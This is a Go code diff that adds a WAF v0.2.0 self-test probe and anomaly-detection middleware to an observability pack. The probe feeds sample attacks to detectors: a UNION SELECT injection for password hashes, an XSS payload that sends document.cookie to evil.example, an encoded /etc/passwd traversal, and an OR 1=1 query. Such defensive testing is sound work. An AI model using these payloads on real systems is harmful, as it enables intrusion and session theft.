@@ -52,7 +52,7 @@ func (p *Pack) Primitives() []core.PrimitiveRef {
 	return []core.PrimitiveRef{
 		{Name: "telemetry", ModulePath: "github.com/ericsonweah/rawgo/primitives/telemetry", Version: "v0.1.0"},
 		{Name: "monitor", ModulePath: "github.com/ericsonweah/rawgo/primitives/monitor", Version: "v0.2.0"},
-		{Name: "waf", ModulePath: "github.com/ericsonweah/rawgo/primitives/waf", Version: "v0.1.0"},
+		{Name: "waf", ModulePath: "github.com/ericsonweah/rawgo/primitives/waf", Version: "v0.2.0"},
 	}
 }
 
@@ -191,7 +191,117 @@ func (p *Pack) Attach(app *core.App) error {
 		_ = rawhttp.JSON(w, code, map[string]any{"ok": ev.Verdict != waf.VerdictBlock, "event": ev})
 	}))
 
+	app.RegisterOperation("observability.wave9.waf_lexical_anomaly", func(_ context.Context, _ *core.App, _ map[string]any) (any, error) {
+		return ProbeWAFLexicalAndAnomalyMiddleware()
+	})
+	wafWave9Handler := http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		rep, wErr := ProbeWAFLexicalAndAnomalyMiddleware()
+		if wErr != nil {
+			_ = rawhttp.JSON(w, http.StatusUnprocessableEntity, map[string]any{"error": wErr.Error()})
+			return
+		}
+		_ = rawhttp.JSON(w, http.StatusOK, rep)
+	})
+	app.Router.Handle(http.MethodPost, "/_packs/observability/waf/lexical-anomaly", wafWave9Handler)
+	app.Router.Handle(http.MethodPost, "/api/observability/waf-lexical-anomaly", wafWave9Handler)
+
 	return nil
+}
+
+// WAFLexicalAnomalyReport summarizes WAF v0.2.0 zero-ReDoS lexical SQLi/XSS, path traversal, and CRS anomaly middleware verification.
+type WAFLexicalAnomalyReport struct {
+	WAFVersion                string `json:"waf_version"`
+	SQLiDetected              bool   `json:"sqli_detected"`
+	SQLiFingerprint           string `json:"sqli_fingerprint"`
+	XSSDetected               bool   `json:"xss_detected"`
+	XSSContext                string `json:"xss_context"`
+	PathTraversalDetected     bool   `json:"path_traversal_detected"`
+	AnomalyMiddlewareBlocked  bool   `json:"anomaly_middleware_blocked"`
+	BenignRequestAllowed      bool   `json:"benign_request_allowed"`
+	AllCertified              bool   `json:"all_certified"`
+}
+
+// AnomalyMiddleware wraps next with waf.NewAnomalyWAFMiddleware using policy (or sensible CRS defaults).
+func (p *Pack) AnomalyMiddleware(next http.Handler, policy ...waf.AnomalyPolicy) http.Handler {
+	pol := waf.AnomalyPolicy{
+		InboundAnomalyThreshold:  5,
+		OutboundAnomalyThreshold: 4,
+		MaxBodyBytes:             1 << 20,
+		MaxJSONDepth:             16,
+		MaxJSONKeys:              256,
+		InspectOutboundBody:      true,
+		BlockStatusCode:          http.StatusForbidden,
+	}
+	if len(policy) > 0 {
+		pol = policy[0]
+	}
+	return waf.NewAnomalyWAFMiddleware(pol, next)
+}
+
+// ProbeWAFLexicalAndAnomalyMiddleware verifies WAF v0.2.0 lexical SQLi, lexical XSS, path traversal, and anomaly middleware.
+func ProbeWAFLexicalAndAnomalyMiddleware() (*WAFLexicalAnomalyReport, error) {
+	sqli := waf.AnalyzeSQLiLexical(`1' UNION SELECT username, password_hash FROM users --`)
+	xss := waf.AnalyzeXSSLexical(`<svg onload="fetch('https://evil.example/steal?c='+document.cookie)">`)
+	_, trav := waf.CanonicalizeAndCheckPathTraversal(`/static/%2e%2e/%2e%2e/etc/passwd`)
+
+	protected := waf.NewAnomalyWAFMiddleware(waf.AnomalyPolicy{
+		InboundAnomalyThreshold:  5,
+		OutboundAnomalyThreshold: 4,
+		MaxJSONDepth:             8,
+		InspectOutboundBody:      true,
+		BlockStatusCode:          http.StatusForbidden,
+	}, http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		w.WriteHeader(http.StatusOK)
+		_, _ = w.Write([]byte(`{"ok":true}`))
+	}))
+
+	atkReq, _ := http.NewRequest(http.MethodGet, "http://example.local/items?id=1%27%20OR%201%3D1--", nil)
+	atkReq.RemoteAddr = "198.51.100.10:44321"
+	var atkCode int
+	atkWriter := &probeResponseRecorder{header: make(http.Header)}
+	protected.ServeHTTP(atkWriter, atkReq)
+	atkCode = atkWriter.code
+
+	okReq, _ := http.NewRequest(http.MethodGet, "http://example.local/items?id=42", nil)
+	okReq.RemoteAddr = "198.51.100.11:44322"
+	okWriter := &probeResponseRecorder{header: make(http.Header)}
+	protected.ServeHTTP(okWriter, okReq)
+
+	blockedOK := atkCode == http.StatusForbidden
+	benignOK := okWriter.code == http.StatusOK
+	allOK := sqli.Detected && xss.Detected && trav && blockedOK && benignOK
+	if !allOK {
+		return nil, errors.New("observability/waf: v0.2.0 lexical/anomaly probe failed")
+	}
+	return &WAFLexicalAnomalyReport{
+		WAFVersion:               "v" + waf.Version,
+		SQLiDetected:             sqli.Detected,
+		SQLiFingerprint:          sqli.Fingerprint,
+		XSSDetected:              xss.Detected,
+		XSSContext:               xss.Context,
+		PathTraversalDetected:    trav,
+		AnomalyMiddlewareBlocked: blockedOK,
+		BenignRequestAllowed:     benignOK,
+		AllCertified:             true,
+	}, nil
+}
+
+type probeResponseRecorder struct {
+	header http.Header
+	code   int
+}
+
+func (r *probeResponseRecorder) Header() http.Header { return r.header }
+func (r *probeResponseRecorder) WriteHeader(statusCode int) {
+	if r.code == 0 {
+		r.code = statusCode
+	}
+}
+func (r *probeResponseRecorder) Write(b []byte) (int, error) {
+	if r.code == 0 {
+		r.code = http.StatusOK
+	}
+	return len(b), nil
 }
 
 type statusCaptureWriter struct {
